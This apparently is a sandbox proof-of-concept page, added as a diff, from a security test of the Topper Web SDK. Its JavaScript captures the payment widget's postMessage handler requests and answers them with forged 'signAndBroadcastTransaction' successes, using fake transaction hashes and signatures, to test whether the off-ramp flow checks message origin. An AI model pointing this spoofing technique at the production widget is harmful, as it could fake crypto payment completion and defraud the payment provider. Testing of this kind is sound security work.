@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>C-01 Test Opener — Topper postMessage origin check (SANDBOX ONLY)</title>
+<style>
+  body { font-family: system-ui, -apple-system, sans-serif; max-width: 900px; margin: 2em auto; padding: 0 1em; color: #1a1a1a; }
+  h1 { font-size: 1.4em; }
+  h2 { font-size: 1.1em; margin-top: 1.5em; }
+  .warn { background: #fff3cd; border: 1px solid #e0a800; padding: 0.8em; border-radius: 6px; }
+  .box { background: #f6f8fa; border: 1px solid #d0d7de; padding: 0.8em; border-radius: 6px; margin-top: 0.8em; }
+  label { display: block; margin-top: 0.6em; font-weight: 600; }
+  input[type=text], select { width: 100%; box-sizing: border-box; padding: 0.5em; margin-top: 0.3em; font-family: monospace; }
+  button { padding: 0.6em 1.2em; margin: 0.5em 0.5em 0 0; cursor: pointer; }
+  button.primary { background: #0969da; color: #fff; border: none; border-radius: 6px; }
+  button.danger { background: #cf222e; color: #fff; border: none; border-radius: 6px; }
+  #log { background: #0d1117; color: #e6edf3; font-family: monospace; font-size: 0.85em; white-space: pre-wrap; word-break: break-word; padding: 0.8em; border-radius: 6px; height: 320px; overflow-y: auto; margin-top: 0.5em; }
+  .status { font-weight: 700; }
+  .status.yes { color: #1a7f37; }
+  .status.no { color: #cf222e; }
+  .status.wait { color: #9a6700; }
+  code { background: #eff1f3; padding: 0.1em 0.3em; border-radius: 4px; }
+  pre { background: #f6f8fa; padding: 0.8em; border-radius: 6px; overflow-x: auto; }
+  small { color: #57606a; }
+</style>
+</head>
+<body>
+<h1>C-01 Test Opener — Topper Web SDK postMessage origin check</h1>
+
+<div class="warn">
+  <strong>SANDBOX ONLY.</strong> This page opens the Topper <strong>sandbox</strong>
+  (<code>app.sandbox.topperpay.com</code>) from a controlled opener page and tests whether it
+  accepts a spoofed handler response from a foreign origin. Never point it at production
+  (<code>app.topperpay.com</code>). No real funds, no real signing, no real KYC documents.
+  Serve this page over HTTP(S) — do <strong>not</strong> open it via <code>file://</code>.
+  Example: <code>python3 -m http.server 8000</code> in this folder, then open
+  <code>http://localhost:8000/c01-test-opener.html</code>.
+</div>
+
+<h2>1. Configuration</h2>
+<div class="box">
+  <label for="widgetUrl">Topper sandbox widget URL (paste the full URL, including a valid <code>bt</code> bootstrap token)</label>
+  <input type="text" id="widgetUrl" value="https://app.sandbox.topperpay.com/?bt=PASTE_BOOTSTRAP_TOKEN_HERE&amp;handlers=signAndBroadcastTransaction">
+  <small>
+    The <code>handlers=signAndBroadcastTransaction</code> parameter is what tells the Topper page
+    the host can sign — it is what the real SDK adds when a handler is registered. Without it the
+    page may never call <code>handle()</code> and may instead use the <code>walletSendUrl</code> redirect path.
+    Add <code>&amp;active_flow=crypto_offramp</code> if the widget supports both flows.
+    The handler is (almost certainly) only reachable in the <strong>off-ramp</strong> flow, so use an
+    off-ramp widget or the portal's off-ramp demo URL.
+  </small>
+
+  <label>Mode</label>
+  <div>
+    <label style="display:inline;font-weight:400"><input type="radio" name="mode" value="listen" checked> Listen only — capture the handler request, do NOT reply (Phase 1)</label><br>
+    <label style="display:inline;font-weight:400"><input type="radio" name="mode" value="spoof"> Spoof — reply to the handler request with a fabricated success (Phase 2)</label>
+  </div>
+
+  <label for="variant">Spoof payload variant (only used in Spoof mode)</label>
+  <select id="variant">
+    <option value="A">A — payload is a fake tx-hash string: "0xabab…ab"</option>
+    <option value="B">B — payload is { transactionHash, signature }</option>
+    <option value="C">C — payload is { hash, signature }</option>
+    <option value="D">D — payload is { signature }</option>
+  </select>
+  <small>Try the variants in order A → D (reload Topper between attempts). The correct shape is unknown
+  because the Topper web app is closed source — Phase 1 tells you what shape the request's <code>data</code>
+  suggests, then pick the matching variant.</small>
+
+  <div style="margin-top:1em">
+    <button class="primary" id="openBtn">Open Topper (new tab)</button>
+    <button id="errBtn">Send ERROR reply (control test)</button>
+    <button id="clearBtn">Clear log</button>
+    <button id="copyBtn">Copy log</button>
+  </div>
+</div>
+
+<h2>2. Status</h2>
+<div class="box">
+  <div>Handler request seen: <span id="stRequest" class="status no">NO</span></div>
+  <div>Request data captured: <span id="stData" class="status no">NO</span></div>
+  <div>Spoof / error reply sent: <span id="stSpoof" class="status no">NO</span></div>
+  <div>Topper's reaction after reply (observe manually in the Topper tab): <span id="stReaction" class="status wait">— not yet observed —</span></div>
+  <div style="margin-top:0.6em"><small>Record the Topper tab's exact screen text after each reply (screenshot it). See the test plan for what counts as VULNERABLE vs NOT EXPLOITABLE.</small></div>
+</div>
+
+<h2>3. Captured handler request</h2>
+<pre id="captured">No handler request captured yet.</pre>
+
+<h2>4. Message log (every postMessage this page receives)</h2>
+<div id="log">[listening…]\n</div>
+
+<script>
+'use strict';
+/* Exact values from topper-web-sdk/src/enums/ (verified in the cloned repo):
+   InternalEvents.RESOLVE_HANDLER = 'resolveHandler'
+   Sources.HANDLER               = '@topper-web-sdk-handler'
+   Sources.EVENT                 = '@topper-web-sdk-event'
+   Handlers.SIGN_AND_BROADCAST_TRANSACTION = 'signAndBroadcastTransaction'
+   Urls.SANDBOX                  = 'https://app.sandbox.topperpay.com'
+*/
+var RESOLVE_HANDLER = 'resolveHandler';
+var HANDLER_SOURCE  = '@topper-web-sdk-handler';
+var SIGN_HANDLER    = 'signAndBroadcastTransaction';
+
+/* Deliberately fake, well-formed values. They must NOT exist on-chain. */
+var FAKE_TX_HASH = '0x' + 'ab'.repeat(32);   // 0x + 64 hex chars
+var FAKE_SIG     = '0x' + 'cd'.repeat(65);   // 0x + 130 hex chars (65 bytes)
+
+var topperWin = null;        // window handle returned by window.open()
+var lastRequestSource = null; // event.source of the last handler request (the Topper window)
+var lastRequestData = null;
+
+var logEl = document.getElementById('log');
+var capturedEl = document.getElementById('captured');
+
+function ts() { return new Date().toISOString().substr(11, 8); }
+function log(msg) {
+  logEl.textContent += '[' + ts() + '] ' + msg + '\n';
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function setStatus(id, text, cls) {
+  var el = document.getElementById(id);
+  el.textContent = text;
+  el.className = 'status ' + cls;
+}
+
+function spoofPayload(variant) {
+  if (variant === 'A') return FAKE_TX_HASH;
+  if (variant === 'B') return { transactionHash: FAKE_TX_HASH, signature: FAKE_SIG };
+  if (variant === 'C') return { hash: FAKE_TX_HASH, signature: FAKE_SIG };
+  if (variant === 'D') return { signature: FAKE_SIG };
+  return FAKE_TX_HASH;
+}
+
+function sendReply(payload, label) {
+  if (!lastRequestSource) { log('!! No handler request seen yet — nothing to reply to.'); return; }
+  var msg = { name: RESOLVE_HANDLER, payload: payload, source: HANDLER_SOURCE };
+  lastRequestSource.postMessage(msg, '*');
+  log('>> SENT ' + label + ' reply to Topper window (origin of this page: ' + window.location.origin + '): ' + JSON.stringify(msg));
+  setStatus('stSpoof', 'YES — ' + label, 'yes');
+}
+
+window.addEventListener('message', function (event) {
+  var d = event.data || {};
+  log('<< RECEIVED message | origin=' + event.origin + ' | name=' + d.name + ' | source=' + d.source + ' | payload=' + JSON.stringify(d.payload));
+
+  if (d.name === RESOLVE_HANDLER && d.source === HANDLER_SOURCE && d.payload) {
+    var handlerName = d.payload.handlerName;
+    lastRequestSource = event.source;
+    lastRequestData = d.payload.data;
+    setStatus('stRequest', 'YES — handlerName=' + handlerName, 'yes');
+    setStatus('stData', d.payload.data ? 'YES' : 'NO (data empty)', d.payload.data ? 'yes' : 'no');
+    capturedEl.textContent = JSON.stringify(d, null, 2);
+    log('*** HANDLER REQUEST captured: handlerName=' + handlerName);
+    log('    data = ' + JSON.stringify(d.payload.data));
+
+    if (handlerName !== SIGN_HANDLER) {
+      log('    (note: this is not signAndBroadcastTransaction — logging only, no reply)');
+      return;
+    }
+    var mode = document.querySelector('input[name="mode"]:checked').value;
+    if (mode === 'spoof') {
+      var variant = document.getElementById('variant').value;
+      var payload = spoofPayload(variant);
+      log('*** SPOOF mode: replying with variant ' + variant + ' (fake success, no signing performed)');
+      sendReply(payload, 'spoof variant ' + variant);
+      setStatus('stReaction', 'OBSERVE the Topper tab now — did it advance / mark the order complete?', 'wait');
+    } else {
+      log('*** LISTEN mode: NOT replying. Copy the data above into the test record, then switch to Spoof mode and reload Topper.');
+    }
+  }
+});
+
+document.getElementById('openBtn').addEventListener('click', function () {
+  var url = document.getElementById('widgetUrl').value.trim();
+  if (!url || url.indexOf('PASTE_BOOTSTRAP_TOKEN_HERE') !== -1) {
+    log('!! Paste a real sandbox widget URL with a valid bt token first.');
+    alert('Paste a real sandbox widget URL (with a valid bt bootstrap token) first.');
+    return;
+  }
+  if (url.indexOf('app.sandbox.topperpay.com') === -1) {
+    if (!confirm('This URL is NOT the Topper sandbox. Open it anyway?')) return;
+  }
+  topperWin = window.open(url, '_blank');
+  log('>> Opened Topper in a new tab: ' + url);
+  log('   Now drive the OFF-RAMP flow in that tab to the "send crypto" step and watch this log.');
+});
+
+document.getElementById('errBtn').addEventListener('click', function () {
+  sendReply({ error: { message: 'C-01 test: handler rejected by test page', name: 'Error' } }, 'ERROR (control)');
+  log('   Control: if the Topper tab now shows a failure/cancel state, the message channel is live and Topper reacts to our replies.');
+  setStatus('stReaction', 'OBSERVE the Topper tab — it should show a failure/cancel state if the channel is live.', 'wait');
+});
+
+document.getElementById('clearBtn').addEventListener('click', function () {
+  logEl.textContent = '';
+  capturedEl.textContent = 'No handler request captured yet.';
+  setStatus('stRequest', 'NO', 'no');
+  setStatus('stData', 'NO', 'no');
+  setStatus('stSpoof', 'NO', 'no');
+  setStatus('stReaction', '— not yet observed —', 'wait');
+  lastRequestSource = null; lastRequestData = null;
+});
+
+document.getElementById('copyBtn').addEventListener('click', function () {
+  var text = 'C-01 test log — ' + new Date().toISOString() + '\n\n' + logEl.textContent +
+    '\n\nCaptured handler request:\n' + capturedEl.textContent;
+  navigator.clipboard.writeText(text).then(function () { log('>> Log copied to clipboard.'); });
+});
+
+log('Test page ready. Origin of this page: ' + window.location.origin);
+log('Listening for postMessage events from the Topper tab…');
+</script>
+</body>
+</html>
